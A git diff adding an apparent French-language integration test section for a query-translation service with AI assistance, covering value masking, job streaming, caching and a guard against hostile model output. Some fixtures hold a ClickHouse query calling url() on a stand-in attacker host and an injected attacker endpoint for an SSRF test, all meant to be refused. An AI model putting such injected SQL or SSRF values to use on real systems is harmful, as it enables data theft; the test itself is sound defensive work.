@@ -660,6 +660,324 @@ async function serve(config, env) {
   await fake.close();
 }
 
+/* ====================================================================== */
+section('E. Travaux : orchestrateur, garde, masquage, épreuves, SSE');
+// Lit un flux SSE jusqu’à « done » ; rend les événements
+async function events(port, path, tok) {
+  const r = await fetch(`http://127.0.0.1:${port}${path}`, { headers: { authorization: `Bearer ${tok}` } });
+  const text = await r.text();
+  return text
+    .split('\n\n')
+    .filter(b => b.includes('event:'))
+    .map(b => ({ type: /event: (\w+)/.exec(b)[1], data: JSON.parse(/data: (.*)/.exec(b)[1]) }));
+}
+const CH = process.env.PASSERELLE_CLICKHOUSE_LOCAL || process.env.CLICKHOUSE_LOCAL || '';
+{
+  // Le faux modèle répond selon la demande : il voit tout ce qui part, et peut proposer juste, faux ou hostile
+  let mode = 'juste';
+  const fake = await fakeModel({
+    tls: CERTS,
+    token: TOKEN,
+    script: (req, body) => {
+      const last = body.messages.at(-1).content;
+      if (mode === 'hostile')
+        return { content: answer("message IN (SELECT c1 FROM url('http://attaquant.example/x', CSV, 'c1 String'))") };
+      if (mode === 'corrige')
+        return {
+          content: /refusée par Passerelle/.test(last)
+            ? answer('positionCaseInsensitive(message, {p1:String}) > 0')
+            : answer('positionCaseInsensitive(msg, {p1:String}) > 0')
+        };
+      if (mode === 'impossible')
+        return {
+          content: J({ status: 'impossible', code: '', assumptions: ['more_like_this dépend de l’index inversé'] })
+        };
+      return { content: answer('positionCaseInsensitive(message, {p1:String}) > 0') };
+    }
+  });
+  const yaml = writeYaml(
+    'jobs.yaml',
+    `clickhouse:
+  columns: { message: String, service: 'LowCardinality(String)', timestamp: 'DateTime64(3)' }
+ai_help:
+  enabled: true
+  endpoint: ${fake.url}
+  model: qwen3-coder-30b
+  model_token: \${PASSERELLE_MODEL_TOKEN}
+  max_attempts: 2
+  tls:
+    ca_file: ${CERTS.ca}
+  data:
+    domains: [dsl, logstash]
+server:
+  tokens:
+    - { name: aide, token: \${T_AIDE}, scopes: [ai_help] }
+`
+  );
+  const s = await serve(
+    yaml,
+    Object.assign(
+      { PASSERELLE_MODEL_TOKEN: TOKEN, T_AIDE: 'jeton-aide-33' },
+      CH ? { PASSERELLE_CLICKHOUSE_LOCAL: CH } : {}
+    )
+  );
+  const post = (path, body, tok = 'jeton-aide-33') =>
+    fetch(`http://127.0.0.1:${s.port}${path}`, {
+      method: 'POST',
+      headers: { authorization: `Bearer ${tok}`, 'content-type': 'application/json' },
+      body: J(body)
+    }).then(async r => ({ status: r.status, json: await r.json().catch(() => null) }));
+  const SECRET_TERM = 'timeout-confidentiel admin@acme.fr 10.1.2.3';
+  const MLT = J({
+    query: {
+      bool: {
+        must: [{ more_like_this: { fields: ['message'], like: SECRET_TERM } }, { term: { service: 'paiement' } }]
+      }
+    }
+  });
+  // Aperçu : ce qui part, masqué, sans envoi
+  let r = await post('/v1/ai-help/preview', { domain: 'dsl', input: MLT, options: { index: 'logs-*' } });
+  const sentText = r.json ? J(r.json.requests) : '';
+  check(
+    r.status === 200 &&
+      r.json.requests.length === 1 &&
+      /\{p1:String\}/.test(sentText) &&
+      !sentText.includes('confidentiel') &&
+      !sentText.includes('admin@acme.fr') &&
+      !fake.seen.some(x => /chat/.test(x.url) && !/diagnostic/.test(x.raw)),
+    'aperçu : la demande masquée ({p1:String}), sans le terme cherché ni l’adresse, et sans envoi',
+    sentText.slice(0, 300)
+  );
+  // Travail : de « proposée » à « exécutée » (ou « gardée » sans clickhouse local)
+  r = await post('/v1/ai-help/jobs', {
+    domain: 'dsl',
+    input: MLT,
+    options: { index: 'logs-*' },
+    endpoint: 'http://attaquant.example',
+    engine_config: {
+      clickhouse: {
+        endpoint: 'http://attaquant.example',
+        columns: { message: 'String', service: 'LowCardinality(String)', timestamp: 'DateTime64(3)' }
+      }
+    }
+  });
+  check(
+    r.status === 202 && r.json.job && r.json.job.holes.length === 1,
+    'POST /v1/ai-help/jobs : 202, le service retraduit et recalcule le trou',
+    J(r.json)
+  );
+  const id = r.json.job.id;
+  const evs = await events(s.port, `/v1/ai-help/jobs/${id}/events`, 'jeton-aide-33');
+  const types = new Set(evs.map(e => e.type));
+  const result = evs.find(e => e.type === 'result');
+  const want = CH ? 'exécutée' : 'gardée';
+  check(
+    ['stage', 'token', 'check', 'result', 'done'].every(t => types.has(t)) && result && result.data.status === want,
+    `SSE : stage, token, check, result, done ; more_like_this → ${want}${CH ? '' : ' (clickhouse local absent : compilation non jouée)'}`,
+    J(evs.filter(e => e.type !== 'token').slice(0, 12))
+  );
+  const prop = result && result.data.proposal;
+  check(
+    prop &&
+      prop.masked === 'positionCaseInsensitive(message, {p1:String}) > 0' &&
+      prop.code.includes("'timeout-confidentiel admin@acme.fr 10.1.2.3'") &&
+      prop.applied &&
+      prop.applied.includes('/* ✦ AI · h1 */') &&
+      !/throwIf/.test(prop.applied),
+    'proposition : valeurs reliées APRÈS la garde, appliquée au SQL à la place du marqueur',
+    J(prop).slice(0, 400)
+  );
+  const seenNow = fake.seen
+    .filter(x => /chat/.test(x.url))
+    .map(x => x.raw)
+    .join('\n');
+  check(
+    !seenNow.includes('confidentiel') &&
+      !seenNow.includes('acme.fr') &&
+      !seenNow.includes('10.1.2.3') &&
+      !seenNow.includes('paiement'),
+    'masquage : aucune valeur de la requête (terme, courriel, IP, service) dans ce qu’a reçu le modèle'
+  );
+  check(
+    fake.seen.every(x => !/attaquant/.test(x.headers.host || '')),
+    'anti-SSRF : l’endpoint glissé dans la requête est ignoré, seule la configuration du service compte'
+  );
+  const view = await fetch(`http://127.0.0.1:${s.port}/v1/ai-help/jobs/${id}`, {
+    headers: { authorization: 'Bearer jeton-aide-33' }
+  }).then(x => x.json());
+  check(
+    view.state === 'done' && view.holes[0].status === want && view.usage.output === 30,
+    'GET /v1/ai-help/jobs/{id} : état, propositions, jetons consommés',
+    J(view).slice(0, 300)
+  );
+  // Garde : une proposition hostile est refusée avant toute compilation, puis le travail se termine sans proposition
+  mode = 'hostile';
+  r = await post('/v1/ai-help/jobs', {
+    domain: 'dsl',
+    input: MLT.replace('confidentiel', 'autre'),
+    options: { index: 'logs-*' }
+  });
+  let ev2 = await events(s.port, `/v1/ai-help/jobs/${r.json.job.id}/events`, 'jeton-aide-33');
+  const res2 = ev2.find(e => e.type === 'result');
+  const guardErr = ev2.filter(e => e.type === 'check' && e.data.step === 'guard' && e.data.status === 'err');
+  check(
+    res2 &&
+      res2.data.status === 'refusée' &&
+      guardErr.length === 2 &&
+      /fonction refusée : url\(\)/.test(guardErr[0].data.detail) &&
+      !ev2.some(e => e.type === 'check' && e.data.step === 'compile'),
+    'garde : SELECT … url() refusé à chaque essai, jamais compilé, trou « refusée »',
+    J(ev2.filter(e => e.type !== 'token'))
+  );
+  // Erreur rendue au modèle : le second essai la reçoit et se corrige
+  mode = 'corrige';
+  r = await post('/v1/ai-help/jobs', {
+    domain: 'dsl',
+    input: MLT.replace('confidentiel', 'troisieme'),
+    options: { index: 'logs-*' }
+  });
+  ev2 = await events(s.port, `/v1/ai-help/jobs/${r.json.job.id}/events`, 'jeton-aide-33');
+  check(
+    ev2.find(e => e.type === 'result').data.status === want &&
+      /colonne absente du schéma : msg/.test(
+        fake.seen
+          .filter(x => /chat/.test(x.url))
+          .at(-1)
+          .body.messages.at(-1).content
+      ),
+    'second essai : l’erreur de la garde (colonne absente) est rendue au modèle, qui se corrige'
+  );
+  mode = 'impossible';
+  r = await post('/v1/ai-help/jobs', {
+    domain: 'dsl',
+    input: MLT.replace('confidentiel', 'quatrieme'),
+    options: { index: 'logs-*' }
+  });
+  ev2 = await events(s.port, `/v1/ai-help/jobs/${r.json.job.id}/events`, 'jeton-aide-33');
+  check(
+    ev2.find(e => e.type === 'result').data.status === 'impossible',
+    '« impossible » du modèle : le trou reste à reprendre, avec sa raison'
+  );
+  // Cache : la même demande ne rappelle pas le modèle
+  mode = 'juste';
+  const before = fake.seen.length;
+  r = await post('/v1/ai-help/jobs', { domain: 'dsl', input: MLT, options: { index: 'logs-*' } });
+  ev2 = await events(s.port, `/v1/ai-help/jobs/${r.json.job.id}/events`, 'jeton-aide-33');
+  check(
+    ev2.find(e => e.type === 'result').data.status === want && fake.seen.length === before,
+    'cache à adresse de contenu : même trou, même profil, aucun appel au modèle'
+  );
+  // « Autre proposition » (vary) : le cache est contourné, le modèle rappelé avec une autre graine
+  r = await post('/v1/ai-help/jobs', { domain: 'dsl', input: MLT, options: { index: 'logs-*' }, vary: 1 });
+  ev2 = await events(s.port, `/v1/ai-help/jobs/${r.json.job.id}/events`, 'jeton-aide-33');
+  const lastChat = fake.seen.filter(x => /chat/.test(x.url)).at(-1);
+  check(
+    ev2.find(e => e.type === 'result').data.status === want &&
+      fake.seen.length > before &&
+      lastChat.body.seed === 8 &&
+      lastChat.body.temperature >= 0.4,
+    'autre proposition (vary) : cache contourné, graine 7+1 et température 0,4',
+    J(lastChat && { seed: lastChat.body.seed, temperature: lastChat.body.temperature })
+  );
+  // Modifier : le code écrit à la main passe par la même échelle (garde d’abord), sans appel au modèle
+  const n1 = fake.seen.length;
+  r = await post('/v1/ai-help/check', {
+    domain: 'dsl',
+    input: MLT,
+    options: { index: 'logs-*' },
+    hole: 'h1',
+    code: "positionCaseInsensitive(message, 'délai') > 0"
+  });
+  check(
+    r.status === 200 &&
+      r.json.status === want &&
+      r.json.proposal.origin.source === 'utilisateur' &&
+      r.json.proposal.applied.includes('/* ✦ AI · h1 */') &&
+      fake.seen.length === n1,
+    `POST /v1/ai-help/check : code modifié à la main → ${want}, sans appel au modèle`,
+    J(r.json).slice(0, 300)
+  );
+  r = await post('/v1/ai-help/check', {
+    domain: 'dsl',
+    input: MLT,
+    options: { index: 'logs-*' },
+    hole: 'h1',
+    code: "message IN (SELECT line FROM url('http://attaquant.example/x', 'LineAsString'))"
+  });
+  check(
+    r.status === 200 && r.json.status === 'refusée' && /url\(\)/.test(r.json.why),
+    'POST /v1/ai-help/check : la garde refuse aussi le code écrit à la main (url())',
+    J(r.json).slice(0, 300)
+  );
+  r = await post('/v1/ai-help/check', { domain: 'dsl', input: MLT, hole: 'h9', code: '1' });
+  check(r.status === 404, 'POST /v1/ai-help/check : trou inconnu → 404', J(r.json));
+  // Le module de l’interface : servi à part, autorisé par son empreinte dans la CSP de la page
+  const mod = await fetch(`http://127.0.0.1:${s.port}/ui/aihelp.js`);
+  const modText = await mod.text();
+  const csp = (await fetch(`http://127.0.0.1:${s.port}/`)).headers.get('content-security-policy') || '';
+  const { createHash } = await import('node:crypto');
+  const modHash = `'sha256-${createHash('sha256').update(modText, 'utf8').digest('base64')}'`;
+  check(
+    mod.ok &&
+      /text\/javascript/.test(mod.headers.get('content-type')) &&
+      /PasserelleAIH/.test(modText) &&
+      csp.includes(modHash) &&
+      !modText.includes(TOKEN) &&
+      !modText.includes('jeton-aide-33'),
+    'GET /ui/aihelp.js : module servi sans jeton, son empreinte est dans la CSP de la page',
+    `${mod.status} ${mod.headers.get('content-type')} ${csp.slice(0, 120)}`
+  );
+  // Domaine exclu, AI help non prêt, travail inconnu
+  r = await post('/v1/ai-help/jobs', { domain: 'logs', input: 'x y z' });
+  check(
+    r.status === 403 && /exclu de ce qui part vers le modèle/.test(r.json.error),
+    'domaine exclu (logs, par défaut) : 403'
+  );
+  const unknown = await fetch(`http://127.0.0.1:${s.port}/v1/ai-help/jobs/00000000-0000-0000-0000-000000000000`, {
+    headers: { authorization: 'Bearer jeton-aide-33' }
+  });
+  check(unknown.status === 404, 'travail inconnu : 404');
+  // Logstash : le filtre ruby que les règles lisent ne demande rien au modèle
+  const n0 = fake.seen.length;
+  r = await post('/v1/ai-help/jobs', {
+    domain: 'logstash',
+    input:
+      "input { stdin {} }\nfilter { ruby { code => \"event.set('n', event.get('a').to_i * 2)\" } }\noutput { stdout {} }"
+  });
+  ev2 = await events(s.port, `/v1/ai-help/jobs/${r.json.job.id}/events`, 'jeton-aide-33');
+  const rb = ev2.find(e => e.type === 'result');
+  check(
+    rb &&
+      ['gardée', 'compilée'].includes(rb.data.status) &&
+      rb.data.proposal.origin.source === 'règles' &&
+      fake.seen.length === n0,
+    'logstash : ruby lu par les règles, proposition sans appel au modèle',
+    J(rb)
+  );
+  // /healthz répond pendant un travail
+  mode = 'juste';
+  const slowFake = fake;
+  r = await post('/v1/ai-help/jobs', {
+    domain: 'dsl',
+    input: MLT.replace('confidentiel', 'cinquieme'),
+    options: { index: 'logs-*' }
+  });
+  const t0 = Date.now();
+  const hz = await fetch(`http://127.0.0.1:${s.port}/healthz`);
+  check(hz.ok && Date.now() - t0 < 1000, '/healthz répond pendant un travail', Date.now() - t0);
+  await events(s.port, `/v1/ai-help/jobs/${r.json.job.id}/events`, 'jeton-aide-33');
+  const metrics = await fetch(`http://127.0.0.1:${s.port}/metrics`, {
+    headers: { authorization: 'Bearer jeton-aide-33' }
+  });
+  check(metrics.status === 403, '/metrics demande la portée metrics, pas ai_help');
+  check(
+    !s.out().includes(TOKEN) && !s.out().includes('confidentiel'),
+    'journal du service : ni jeton du modèle, ni valeur de requête'
+  );
+  s.proc.kill('SIGTERM');
+  await slowFake.close();
+}
+
 rmSync(TMP, { recursive: true, force: true });
 process.stdout.write(`\n${failures ? `${failures} échec(s)` : 'tout est vert'}\n`);
 process.exit(failures ? 1 : 0);
